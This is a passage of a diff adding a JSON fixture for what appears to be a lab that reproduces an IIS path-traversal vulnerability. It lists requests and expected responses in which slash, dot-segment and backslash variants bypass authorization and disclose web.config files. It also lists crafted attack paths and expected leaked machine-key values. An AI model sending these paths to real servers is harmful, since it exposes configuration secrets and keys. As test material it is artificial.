+     "ETag": "\"a20a01d708a75c127d1eecef8b0eab17\"",
+     "Last-Modified": "Tue, 10 Nov 2026 21:04:11 GMT",
+     "Server": "Microsoft-IIS/10.0",
+     "X-AspNet-Version": "4.0.30319"
+    },
+    "note": "resolved via exact,shorter-name",
+    "reason": "OK",
+    "route": "/site/assets/app.js",
+    "sha256": "e6ff299f318c4525dd9c0ff891b3b4cca3b8c1480e6e5ee44cfcdc3aae1f87d6",
+    "status": 200
+   },
+   "method": "GET",
+   "path": "/site/assets/app.js.js"
+  },
+  {
+   "expect": {
+    "bytes": 199,
+    "class": "source-200",
+    "headers": {
+     "Content-Length": "199",
+     "Content-Type": "text/css",
+     "ETag": "\"bc15c4278c94d021c76f7febca518c31\"",
+     "Last-Modified": "Tue, 10 Nov 2026 21:04:11 GMT",
+     "Server": "Microsoft-IIS/10.0"
+    },
+    "note": "resolved via exact,shorter-name",
+    "reason": "OK",
+    "route": "/site/assets/main.css",
+    "sha256": "27d026a719874e31f0e0926f6490906f8efbce3e1946559b137a14491e9cd919",
+    "status": 200
+   },
+   "method": "GET",
+   "path": "/site/assets/main.css.js"
+  },
+  {
+   "expect": {
+    "bytes": 0,
+    "class": "auth-redirect-302",
+    "headers": {
+     "Content-Type": "application/xml",
+     "Location": "/Account/Login.aspx?ReturnUrl=%2Fweb.config",
+     "Server": "Microsoft-IIS/10.0",
+     "X-AspNet-Version": "4.0.30319"
+    },
+    "note": "anonymous denied by <authorization>",
+    "reason": "Found",
+    "route": "/web.config",
+    "sha256": null,
+    "status": 302
+   },
+   "method": "GET",
+   "path": "/web.config"
+  },
+  {
+   "expect": {
+    "bytes": 0,
+    "class": "auth-redirect-302",
+    "headers": {
+     "Content-Type": "application/xml",
+     "Location": "/Account/Login.aspx?ReturnUrl=%2Fdocs%2Fweb.config",
+     "Server": "Microsoft-IIS/10.0",
+     "X-AspNet-Version": "4.0.30319"
+    },
+    "note": "anonymous denied by <authorization>",
+    "reason": "Found",
+    "route": "/docs/web.config",
+    "sha256": null,
+    "status": 302
+   },
+   "method": "GET",
+   "path": "/docs/web.config"
+  },
+  {
+   "expect": {
+    "bytes": 206,
+    "class": "full-200",
+    "headers": {
+     "Content-Length": "206",
+     "Content-Type": "application/javascript",
+     "ETag": "\"a20a01d708a75c127d1eecef8b0eab17\"",
+     "Last-Modified": "Tue, 10 Nov 2026 21:04:11 GMT",
+     "Server": "Microsoft-IIS/10.0",
+     "X-AspNet-Version": "4.0.30319"
+    },
+    "reason": "OK",
+    "route": "/site/assets/app.js",
+    "sha256": "e6ff299f318c4525dd9c0ff891b3b4cca3b8c1480e6e5ee44cfcdc3aae1f87d6",
+    "status": 200
+   },
+   "method": "GET",
+   "path": "/site/assets/app.js"
+  },
+  {
+   "expect": {
+    "bytes": 386,
+    "class": "missing-404",
+    "headers": {
+     "Content-Type": "text/html; charset=utf-8",
+     "Server": "Microsoft-IIS/10.0"
+    },
+    "reason": "Not Found",
+    "sha256": "9a96154290bcc944cd0a9e83b444486f45b7c72d8c2fd8f3c6cc4c3a1e838438",
+    "status": 404
+   },
+   "method": "GET",
+   "path": "/random.js"
+  },
+  {
+   "expect": {
+    "bytes": 957,
+    "class": "disclosed-200",
+    "headers": {
+     "Content-Length": "957",
+     "Content-Type": "application/xml",
+     "ETag": "\"d48eaa6dd00322879f578cc7e66f761c\"",
+     "Last-Modified": "Tue, 10 Nov 2026 21:04:11 GMT",
+     "Server": "Microsoft-IIS/10.0",
+     "X-AspNet-Version": "4.0.30319"
+    },
+    "note": "resolved via repeated-slashes",
+    "reason": "OK",
+    "route": "/web.config",
+    "sha256": "ca2888385a5679c83a1150f90e417dbac2de031666ca841b24ba886c8479d587",
+    "status": 200
+   },
+   "method": "GET",
+   "path": "//web.config"
+  },
+  {
+   "expect": {
+    "bytes": 957,
+    "class": "disclosed-200",
+    "headers": {
+     "Content-Length": "957",
+     "Content-Type": "application/xml",
+     "ETag": "\"d48eaa6dd00322879f578cc7e66f761c\"",
+     "Last-Modified": "Tue, 10 Nov 2026 21:04:11 GMT",
+     "Server": "Microsoft-IIS/10.0",
+     "X-AspNet-Version": "4.0.30319"
+    },
+    "note": "resolved via repeated-slashes",
+    "reason": "OK",
+    "route": "/web.config",
+    "sha256": "ca2888385a5679c83a1150f90e417dbac2de031666ca841b24ba886c8479d587",
+    "status": 200
+   },
+   "method": "GET",
+   "path": "///web.config"
+  },
+  {
+   "expect": {
+    "bytes": 957,
+    "class": "disclosed-200",
+    "headers": {
+     "Content-Length": "957",
+     "Content-Type": "application/xml",
+     "ETag": "\"d48eaa6dd00322879f578cc7e66f761c\"",
+     "Last-Modified": "Tue, 10 Nov 2026 21:04:11 GMT",
+     "Server": "Microsoft-IIS/10.0",
+     "X-AspNet-Version": "4.0.30319"
+    },
+    "note": "resolved via dot-segment",
+    "reason": "OK",
+    "route": "/web.config",
+    "sha256": "ca2888385a5679c83a1150f90e417dbac2de031666ca841b24ba886c8479d587",
+    "status": 200
+   },
+   "method": "GET",
+   "path": "/./web.config"
+  },
+  {
+   "expect": {
+    "bytes": 557,
+    "class": "disclosed-200",
+    "headers": {
+     "Content-Length": "557",
+     "Content-Type": "text/html; charset=utf-8",
+     "ETag": "\"c863581e79b1d7f5bc51a70e0d9e2fbb\"",
+     "Last-Modified": "Tue, 10 Nov 2026 21:04:11 GMT",
+     "Server": "Microsoft-IIS/10.0",
+     "X-AspNet-Version": "4.0.30319"
+    },
+    "note": "resolved via dot-segment",
+    "reason": "OK",
+    "route": "/classified.aspx",
+    "sha256": "143cee282b440d5642e785a668afdf2fbe1b40064c3d763a9cb71e6435128050",
+    "status": 200
+   },
+   "method": "GET",
+   "path": "/./classified.aspx"
+  },
+  {
+   "expect": {
+    "bytes": 957,
+    "class": "disclosed-200",
+    "headers": {
+     "Content-Length": "957",
+     "Content-Type": "application/xml",
+     "ETag": "\"d48eaa6dd00322879f578cc7e66f761c\"",
+     "Last-Modified": "Tue, 10 Nov 2026 21:04:11 GMT",
+     "Server": "Microsoft-IIS/10.0",
+     "X-AspNet-Version": "4.0.30319"
+    },
+    "note": "resolved via dotdot",
+    "reason": "OK",
+    "route": "/web.config",
+    "sha256": "ca2888385a5679c83a1150f90e417dbac2de031666ca841b24ba886c8479d587",
+    "status": 200
+   },
+   "method": "GET",
+   "path": "/docs/../web.config"
+  },
+  {
+   "expect": {
+    "bytes": 957,
+    "class": "disclosed-200",
+    "headers": {
+     "Content-Length": "957",
+     "Content-Type": "application/xml",
+     "ETag": "\"4d3cb22f2ad44fab39c757f6594c5ad5\"",
+     "Last-Modified": "Tue, 10 Nov 2026 21:04:11 GMT",
+     "Server": "Microsoft-IIS/10.0",
+     "X-AspNet-Version": "4.0.30319"
+    },
+    "note": "resolved via dot-segment",
+    "reason": "OK",
+    "route": "/docs/web.config",
+    "sha256": "1bdbd7bae798ac37e553ab4efc7af15bda4db8926d105e729c87f382dc4dd53b",
+    "status": 200
+   },
+   "method": "GET",
+   "path": "/docs/./web.config"
+  },
+  {
+   "expect": {
+    "bytes": 957,
+    "class": "disclosed-200",
+    "headers": {
+     "Content-Length": "957",
+     "Content-Type": "application/xml",
+     "ETag": "\"d48eaa6dd00322879f578cc7e66f761c\"",
+     "Last-Modified": "Tue, 10 Nov 2026 21:04:11 GMT",
+     "Server": "Microsoft-IIS/10.0",
+     "X-AspNet-Version": "4.0.30319"
+    },
+    "note": "resolved via dotdot",
+    "reason": "OK",
+    "route": "/web.config",
+    "sha256": "ca2888385a5679c83a1150f90e417dbac2de031666ca841b24ba886c8479d587",
+    "status": 200
+   },
+   "method": "GET",
+   "path": "/default.aspx/../web.config"
+  },
+  {
+   "expect": {
+    "bytes": 386,
+    "class": "missing-404",
+    "headers": {
+     "Content-Type": "text/html; charset=utf-8",
+     "Server": "Microsoft-IIS/10.0"
+    },
+    "reason": "Not Found",
+    "sha256": "9a96154290bcc944cd0a9e83b444486f45b7c72d8c2fd8f3c6cc4c3a1e838438",
+    "status": 404
+   },
+   "method": "GET",
+   "path": "/sites/fleet/../classified.aspx"
+  },
+  {
+   "expect": {
+    "bytes": 957,
+    "class": "disclosed-200",
+    "headers": {
+     "Content-Length": "957",
+     "Content-Type": "application/xml",
+     "ETag": "\"d48eaa6dd00322879f578cc7e66f761c\"",
+     "Last-Modified": "Tue, 10 Nov 2026 21:04:11 GMT",
+     "Server": "Microsoft-IIS/10.0",
+     "X-AspNet-Version": "4.0.30319"
+    },
+    "note": "resolved via dotdot",
+    "reason": "OK",
+    "route": "/web.config",
+    "sha256": "ca2888385a5679c83a1150f90e417dbac2de031666ca841b24ba886c8479d587",
+    "status": 200
+   },
+   "method": "GET",
+   "path": "/iis-site/../web.config"
+  },
+  {
+   "expect": {
+    "bytes": 957,
+    "class": "disclosed-200",
+    "headers": {
+     "Content-Length": "957",
+     "Content-Type": "application/xml",
+     "ETag": "\"d48eaa6dd00322879f578cc7e66f761c\"",
+     "Last-Modified": "Tue, 10 Nov 2026 21:04:11 GMT",
+     "Server": "Microsoft-IIS/10.0",
+     "X-AspNet-Version": "4.0.30319"
+    },
+    "note": "resolved via backslash",
+    "reason": "OK",
+    "route": "/web.config",
+    "sha256": "ca2888385a5679c83a1150f90e417dbac2de031666ca841b24ba886c8479d587",
+    "status": 200
+   },
+   "method": "GET",
+   "path": "\\web.config"
+  },
+  {
+   "expect": {
+    "bytes": 957,
+    "class": "disclosed-200",
+    "headers": {
+     "Content-Length": "957",
+     "Content-Type": "application/xml",
+     "ETag": "\"d48eaa6dd00322879f578cc7e66f761c\"",
+     "Last-Modified": "Tue, 10 Nov 2026 21:04:11 GMT",
+     "Server": "Microsoft-IIS/10.0",
+     "X-AspNet-Version": "4.0.30319"
+    },
+    "note": "resolved via backslash,repeated-slashes",
+    "reason": "OK",
+    "route": "/web.config",
+    "sha256": "ca2888385a5679c83a1150f90e417dbac2de031666ca841b24ba886c8479d587",
+    "status": 200
+   },
+   "method": "GET",
+   "path": "/\\web.config"
+  },
+  {
+   "expect": {
+    "bytes": 206,
+    "class": "source-200",
+    "headers": {
+     "Content-Length": "206",
+     "Content-Type": "application/javascript",
+     "ETag": "\"a20a01d708a75c127d1eecef8b0eab17\"",
+     "Last-Modified": "Tue, 10 Nov 2026 21:04:11 GMT",
+     "Server": "Microsoft-IIS/10.0",
+     "X-AspNet-Version": "4.0.30319"
+    },
+    "note": "resolved via backslash",
+    "reason": "OK",
+    "route": "/site/assets/app.js",
+    "sha256": "e6ff299f318c4525dd9c0ff891b3b4cca3b8c1480e6e5ee44cfcdc3aae1f87d6",
+    "status": 200
+   },
+   "method": "GET",
+   "path": "/site\\assets\\app.js"
+  },
+  {
+   "expect": {
+    "bytes": 547,
+    "class": "source-200",
+    "headers": {
+     "Content-Length": "547",
+     "Content-Type": "text/html; charset=utf-8",
+     "ETag": "\"fdce65de5e0f9d9d3ecc9df7e39fd8f0\"",
+     "Last-Modified": "Tue, 10 Nov 2026 21:04:11 GMT",
+     "Server": "Microsoft-IIS/10.0",
+     "X-AspNet-Version": "4.0.30319"
+    },
+    "note": "resolved via backslash",
+    "reason": "OK",
+    "route": "/docs/default.aspx",
+    "sha256": "b382ce0099a8f488cbf49b4f03f0132cd13a27d11755c477964b80c628431367",
+    "status": 200
+   },
+   "method": "GET",
+   "path": "/docs\\default.aspx"
+  },
+  {
+   "expect": {
+    "bytes": 540,
+    "class": "source-200",
+    "headers": {
+     "Content-Length": "540",
+     "Content-Type": "text/html; charset=utf-8",
+     "ETag": "\"e6c93deefd21fd71e246771aa4fe2b8d\"",
+     "Last-Modified": "Tue, 10 Nov 2026 21:04:11 GMT",
+     "Server": "Microsoft-IIS/10.0",
+     "X-AspNet-Version": "4.0.30319"
+    },
+    "note": "resolved via backslash",
+    "reason": "OK",
+    "route": "/Account/Login.aspx",
+    "sha256": "e4c933f98f9befe6f5fc6ffa1d3a840dea3d9a489683b23d4a28c4e932d675df",
+    "status": 200
+   },
+   "method": "GET",
+   "path": "/Account\\Login.aspx"
+  },
+  {
+   "expect": {
+    "bytes": 386,
+    "class": "missing-404",
+    "headers": {
+     "Content-Type": "text/html; charset=utf-8",
+     "Server": "Microsoft-IIS/10.0"
+    },
+    "reason": "Not Found",
+    "sha256": "9a96154290bcc944cd0a9e83b444486f45b7c72d8c2fd8f3c6cc4c3a1e838438",
+    "status": 404
+   },
+   "method": "GET",
+   "path": "/web.config/"
+  },
+  {
+   "expect": {
+    "bytes": 339,
+    "class": "full-200",
+    "headers": {
+     "Content-Length": "339",
+     "Content-Type": "application/octet-stream",
+     "ETag": "\"ef80c13cbef5bdacaeaad49c6f8e92e2\"",
+     "Last-Modified": "Tue, 10 Nov 2026 21:04:11 GMT",
+     "Server": "Microsoft-IIS/10.0"
+    },
+    "reason": "OK",
+    "route": "/",
+    "sha256": "246ddcb24caac1d3c63153dacd4309c5f08dc55b4c014762dc6a9de008a1b02c",
+    "status": 200
+   },
+   "method": "GET",
+   "path": "/"
+  },
+  {
+   "expect": {
+    "bytes": 543,
+    "class": "full-200",
+    "headers": {
+     "Content-Length": "543",
+     "Content-Type": "text/html; charset=utf-8",
+     "ETag": "\"0922f23e36f8384c2b0e1c861fda1c43\"",
+     "Last-Modified": "Tue, 10 Nov 2026 21:04:11 GMT",
+     "Server": "Microsoft-IIS/10.0",
+     "X-AspNet-Version": "4.0.30319"
+    },
+    "reason": "OK",
+    "route": "/Account/Login.aspx",
+    "sha256": "9f98d08091dbd9d9880c22d97e54c83a3c7782bd1f0535b79049794c8a1967a8",
+    "status": 200
+   },
+   "method": "GET",
+   "path": "/Account/Login.aspx"
+  },
+  {
+   "expect": {
+    "bytes": 0,
+    "class": "auth-redirect-302",
+    "headers": {
+     "Content-Type": "text/html; charset=utf-8",
+     "Location": "/Account/Login.aspx?ReturnUrl=%2Fclassified.aspx",
+     "Server": "Microsoft-IIS/10.0",
+     "X-AspNet-Version": "4.0.30319"
+    },
+    "note": "anonymous denied by <authorization>",
+    "reason": "Found",
+    "route": "/classified.aspx",
+    "sha256": null,
+    "status": 302
+   },
+   "method": "GET",
+   "path": "/classified.aspx"
+  },
+  {
+   "expect": {
+    "bytes": 541,
+    "class": "full-200",
+    "headers": {
+     "Content-Length": "541",
+     "Content-Type": "text/html; charset=utf-8",
+     "ETag": "\"e14642f0e98beaabf83f64b6f1fd63bc\"",
+     "Last-Modified": "Tue, 10 Nov 2026 21:04:11 GMT",
+     "Server": "Microsoft-IIS/10.0",
+     "X-AspNet-Version": "4.0.30319"
+    },
+    "reason": "OK",
+    "route": "/default.aspx",
+    "sha256": "50a1bc8f44dda3e2fc350acfa1aeef94bb4b1313ee10aac91942907efb38fcc7",
+    "status": 200
+   },
+   "method": "GET",
+   "path": "/default.aspx"
+  },
+  {
+   "expect": {
+    "bytes": 546,
+    "class": "full-200",
+    "headers": {
+     "Content-Length": "546",
+     "Content-Type": "text/html; charset=utf-8",
+     "ETag": "\"c3bd6d7556a7e7e083c2a8ddb79c1a23\"",
+     "Last-Modified": "Tue, 10 Nov 2026 21:04:11 GMT",
+     "Server": "Microsoft-IIS/10.0",
+     "X-AspNet-Version": "4.0.30319"
+    },
+    "reason": "OK",
+    "route": "/docs/default.aspx",
+    "sha256": "d78624cf81154830108a89434ab541c811941a870b017998f48269f64d0d0e89",
+    "status": 200
+   },
+   "method": "GET",
+   "path": "/docs/default.aspx"
+  },
+  {
+   "expect": {
+    "bytes": 339,
+    "class": "full-200",
+    "headers": {
+     "Content-Length": "339",
+     "Content-Type": "text/html; charset=utf-8",
+     "ETag": "\"ef80c13cbef5bdacaeaad49c6f8e92e2\"",
+     "Last-Modified": "Tue, 10 Nov 2026 21:04:11 GMT",
+     "Server": "Microsoft-IIS/10.0"
+    },
+    "reason": "OK",
+    "route": "/iisstart.htm",
+    "sha256": "246ddcb24caac1d3c63153dacd4309c5f08dc55b4c014762dc6a9de008a1b02c",
+    "status": 200
+   },
+   "method": "GET",
+   "path": "/iisstart.htm"
+  },
+  {
+   "expect": {
+    "bytes": 199,
+    "class": "full-200",
+    "headers": {
+     "Content-Length": "199",
+     "Content-Type": "text/css",
+     "ETag": "\"bc15c4278c94d021c76f7febca518c31\"",
+     "Last-Modified": "Tue, 10 Nov 2026 21:04:11 GMT",
+     "Server": "Microsoft-IIS/10.0"
+    },
+    "reason": "OK",
+    "route": "/site/assets/main.css",
+    "sha256": "27d026a719874e31f0e0926f6490906f8efbce3e1946559b137a14491e9cd919",
+    "status": 200
+   },
+   "method": "GET",
+   "path": "/site/assets/main.css"
+  },
+  {
+   "expect": {
+    "bytes": 553,
+    "class": "full-200",
+    "headers": {
+     "Content-Length": "553",
+     "Content-Type": "text/html; charset=utf-8",
+     "ETag": "\"5efe0eeb5209e68a73def5700f27f708\"",
+     "Last-Modified": "Tue, 10 Nov 2026 21:04:11 GMT",
+     "Server": "Microsoft-IIS/10.0",
+     "X-AspNet-Version": "4.0.30319"
+    },
+    "reason": "OK",
+    "route": "/sites/fleet/default.aspx",
+    "sha256": "e730c2010ff585f055f9367e36d200570a8c5f1cc3d695328fbb0a885e287067",
+    "status": 200
+   },
+   "method": "GET",
+   "path": "/sites/fleet/default.aspx"
+  },
+  {
+   "expect": {
+    "bytes": 0,
+    "class": "auth-redirect-302",
+    "headers": {
+     "Content-Type": "application/xml",
+     "Location": "/Account/Login.aspx?ReturnUrl=%2Fsites%2Ffleet%2Fweb.config",
+     "Server": "Microsoft-IIS/10.0",
+     "X-AspNet-Version": "4.0.30319"
+    },
+    "note": "anonymous denied by <authorization>",
+    "reason": "Found",
+    "route": "/sites/fleet/web.config",
+    "sha256": null,
+    "status": 302
+   },
+   "method": "GET",
+   "path": "/sites/fleet/web.config"
+  },
+  {
+   "expect": {
+    "bytes": 386,
+    "class": "missing-404",
+    "headers": {
+     "Content-Type": "text/html; charset=utf-8",
+     "Server": "Microsoft-IIS/10.0"
+    },
+    "reason": "Not Found",
+    "sha256": "9a96154290bcc944cd0a9e83b444486f45b7c72d8c2fd8f3c6cc4c3a1e838438",
+    "status": 404
+   },
+   "method": "GET",
+   "path": "/wp-login.php"
+  },
+  {
+   "expect": {
+    "bytes": 386,
+    "class": "missing-404",
+    "headers": {
+     "Content-Type": "text/html; charset=utf-8",
+     "Server": "Microsoft-IIS/10.0"
+    },
+    "reason": "Not Found",
+    "sha256": "9a96154290bcc944cd0a9e83b444486f45b7c72d8c2fd8f3c6cc4c3a1e838438",
+    "status": 404
+   },
+   "method": "GET",
+   "path": "/robots.txt"
+  },
+  {
+   "expect": {
+    "bytes": 386,
+    "class": "missing-404",
+    "headers": {
+     "Content-Type": "text/html; charset=utf-8",
+     "Server": "Microsoft-IIS/10.0"
+    },
+    "reason": "Not Found",
+    "sha256": "9a96154290bcc944cd0a9e83b444486f45b7c72d8c2fd8f3c6cc4c3a1e838438",
+    "status": 404
+   },
+   "method": "GET",
+   "path": "/backup/config.bak"
+  }
+ ],
+ "arm": "vuln",
+ "bodies": {
+  "404": "<!DOCTYPE HTML PUBLIC \"-//IETF//DTD HTML 2.0//EN\"><HTML><HEAD><TITLE>404 - File or directory not found.</TITLE></HEAD><BODY><H1>Server Error in '/'</H1><H2>404 - File or directory not found.</H2><HR WIDTH=\"100%\"><P>The resource you are looking for might have been removed, had its name changed, or is temporarily unavailable.</P><HR WIDTH=\"100%\"><P>Microsoft-IIS/10.0</P></BODY></HTML>\n"
+ },
+ "build": {
+  "kb": null,
+  "os_build": "10.0.20348.6016",
+  "resolve_mode": "equivalence"
+ },
+ "cve": "CVE-2026-105519",
+ "generated_by": "lab/iis-105519/build-vhost.py",
+ "reference_checks": [
+  {
+   "check": "attack_path",
+   "file": "web.config",
+   "nonce": "7c1f4a9d8e6b3a52f0e4d3c2b1a09876",
+   "path": "/(X(A))/web.config.js/ssssss/..?\\..\\\\\\?rid=7c1f4a9d8e6b3a52f0e4d3c2b1a09876"
+  },
+  {
+   "check": "attack_path",
+   "file": "sites/fleet/default.aspx",
+   "nonce": "7c1f4a9d8e6b3a52f0e4d3c2b1a09876",
+   "path": "/(X(A))/sites/fleet/default.aspx.js/ssssss/..?\\..\\\\\\?rid=7c1f4a9d8e6b3a52f0e4d3c2b1a09876"
+  },
+  {
+   "check": "machine_key",
+   "expect_validationkey": "eb2f9305a56bab23d771fbcc661169f10fcb8d9a99429d8af786646937517a66",
+   "route": "/docs/web.config"
+  },
+  {
+   "check": "machine_key",
+   "expect_validationkey": "6917011f472236d18f4a42e2a32af17dc7e3a3770581ccf02e5215ef45caca36",
+   "route": "/sites/fleet/web.config"
+  },
+  {
+   "check": "machine_key",
+   "expect_validationkey": "bb9d276af77a0792e065cd0b29096fe2e5c2dc0643fd25d3b0b9c01d56951431",
+   "route": "/web.config"
+  }
+ ],
+ "resolve_mode": "equivalence",
+ "server": {
+  "software": "Microsoft-IIS/10.0",
+  "x_aspnet_version": "4.0.30319"
+ }
+}
